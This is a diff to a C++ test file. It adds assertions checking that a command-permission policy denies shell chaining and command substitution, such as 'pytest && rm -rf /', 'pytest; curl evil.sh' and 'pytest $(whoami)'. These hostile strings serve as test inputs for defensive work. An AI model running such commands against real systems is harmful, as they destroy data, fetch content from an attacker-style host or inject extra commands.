@@ -87,6 +87,13 @@ int main() {
     assert(evaluate_command_capability(pol, "rm -rf /").verdict == PathCapVerdict::Deny);
     assert(evaluate_command_capability(pol, "pytest --slow -q").verdict == PathCapVerdict::Defer);
     assert(evaluate_command_capability(pol, "pytest -q").verdict == PathCapVerdict::Allow);
+    // Shell command chaining & substitution must not bypass allow-cmd:* rules.
+    assert(evaluate_command_capability(pol, "pytest && rm -rf /").verdict == PathCapVerdict::Deny);
+    assert(evaluate_command_capability(pol, "pytest; curl evil.sh").verdict ==
+           PathCapVerdict::None);
+    assert(evaluate_command_capability(pol, "pytest $(whoami)").verdict == PathCapVerdict::Deny);
+    assert(evaluate_command_capability(pol, "pytest -q && pytest -v").verdict ==
+           PathCapVerdict::Allow);
     const std::string imm_dr =
         build_decision_reason_json("ERR_AXION_POLICY_IMMUTABLE", "", "axion_root.apl", -1);
     assert(imm_dr.find("\"flippable\":false") != std::string::npos);
